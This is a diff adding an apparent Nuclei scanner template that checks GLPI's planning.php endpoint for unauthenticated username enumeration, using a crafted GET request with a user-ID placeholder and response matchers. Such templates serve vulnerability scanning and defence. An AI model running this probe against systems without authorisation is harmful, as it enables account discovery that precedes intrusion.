@@ -1,0 +1,25 @@
+id: glpi-planning-user-enum
+info:
+  name: GLPI Planning - Unauthenticated Username Enumeration
+  severity: medium
+  tags:
+  - glpi
+  - planning
+  - enum
+  - unauth
+  - vuln
+requests:
+- raw:
+  - 'GET /front/planning.php?genical=1&checkavailability=1&itemtype=User&users_id={{uid}}&begin=2000-01-01&end=2000-01-02
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body, "fs-4")
+    - status_code == 200
+    condition: and
